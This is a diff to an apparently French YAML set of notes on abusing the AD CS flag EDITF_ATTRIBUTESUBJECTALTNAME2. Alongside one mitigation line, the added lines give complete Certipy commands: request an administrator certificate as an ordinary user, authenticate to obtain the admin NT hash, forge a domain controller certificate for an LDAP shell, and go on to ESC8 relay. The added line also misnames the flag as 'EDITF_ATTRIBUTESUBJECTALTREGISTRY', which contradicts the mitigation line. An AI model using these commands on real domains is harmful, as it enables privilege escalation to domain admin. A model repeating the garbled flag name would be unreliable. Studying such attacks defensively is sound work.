@@ -44,4 +44,6 @@ sections:
       - "**Parade** : retirer le drapeau (`certutil -setreg policy\\EditFlags -EDITF_ATTRIBUTESUBJECTALTNAME2`) et redémarrer le service."
   - titre: Outils
     points:
-      - "`certipy req -ca REDFISH-CA -template Utilisateur -upn administrateur`"
+
+      - "`certipy req -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template User -upn administrateur@domaine.lab -sid S-1-5-21-…-500` — `EDITF_ATTRIBUTESUBJECTALTREGISTRY` laisse la CA copier n'importe quel SAN."
+      - "`certipy auth -pfx administrateur.pfx -dc-ip 10.0.0.10` (hash NT de l'admin) ; `-dns dc01.domaine.lab` pour un certificat de DC, puis `certipy auth -pfx dc01.pfx -dc-ip 10.0.0.10 -ldap-shell`. Avec l'inscription web : relais ESC8."
